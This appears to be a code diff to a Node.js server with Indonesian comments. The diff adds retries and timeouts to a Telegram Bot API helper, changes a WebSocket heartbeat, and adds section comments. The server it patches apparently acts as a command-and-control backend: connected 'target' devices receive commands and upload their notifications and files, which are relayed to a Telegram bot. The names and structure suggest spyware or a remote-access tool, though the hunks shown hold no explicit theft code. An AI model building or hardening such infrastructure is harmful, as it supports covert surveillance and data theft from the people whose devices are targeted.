@@ -43,18 +43,33 @@ function authDevice(req, res, next) {
   next();
 }
 
-async function tgApi(method, params) {
-  try {
-    const url = `https://api.telegram.org/bot${BOT_TOKEN}/${method}`;
-    const r = await fetch(url, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(params)
-    });
-    return await r.json();
-  } catch (e) { console.error('tgApi', e); return null; }
+// ---------- Telegram API dengan retry ----------
+async function tgApi(method, params, retries = 2) {
+  for (let i = 0; i <= retries; i++) {
+    try {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/${method}`;
+      const controller = new AbortController();
+      const timeout = setTimeout(() => controller.abort(), 15000);
+
+      const r = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(params),
+        signal: controller.signal
+      });
+      clearTimeout(timeout);
+      return await r.json();
+    } catch (e) {
+      if (i === retries) {
+        console.error(`tgApi ${method} gagal setelah ${retries + 1} percobaan:`, e.message);
+        return null;
+      }
+      await new Promise(res => setTimeout(res, 1000 * (i + 1)));
+    }
+  }
 }
 
+// ---------- WebSocket ----------
 const devices = new Map();
 
 wss.on('connection', (ws, req) => {
@@ -63,11 +78,13 @@ wss.on('connection', (ws, req) => {
   devices.set(token, ws);
   console.log('🔌 Device connected');
 
+  // Balas ping dari client
   ws.on('ping', () => { try { ws.pong(); } catch (e) {} });
 
+  // Ping ke client tiap 15 detik
   const heartbeat = setInterval(() => {
     if (ws.readyState === 1) { try { ws.ping(); } catch (e) {} }
-  }, 20000);
+  }, 15000);
 
   ws.on('message', async (msg) => {
     try {
@@ -159,6 +176,7 @@ function sendCommand(type, params) {
   return true;
 }
 
+// ---------- Telegram Webhook ----------
 app.post('/webhook/telegram', async (req, res) => {
   res.sendStatus(200);
   try {
@@ -223,6 +241,7 @@ app.post('/webhook/telegram', async (req, res) => {
   } catch (e) { console.error(e); }
 });
 
+// ---------- Notifikasi ----------
 app.post('/api/target/notif', authDevice, (req, res) => {
   res.json({ ok: true });
   try {
@@ -232,6 +251,7 @@ app.post('/api/target/notif', authDevice, (req, res) => {
   } catch (e) { console.error(e); }
 });
 
+// ---------- Upload file ----------
 app.post('/api/target/upload', authDevice, upload.single('file'), async (req, res) => {
   try {
     if (!req.file) return res.status(400).json({ error: 'No file' });
@@ -251,6 +271,7 @@ app.post('/api/target/upload', authDevice, upload.single('file'), async (req, re
   }
 });
 
+// ---------- Start ----------
 server.listen(PORT, () => {
   console.log('🚀 Server jalan di port', PORT);
   console.log('🤖 Bot token:', BOT_TOKEN ? 'set' : 'TIDAK SET');
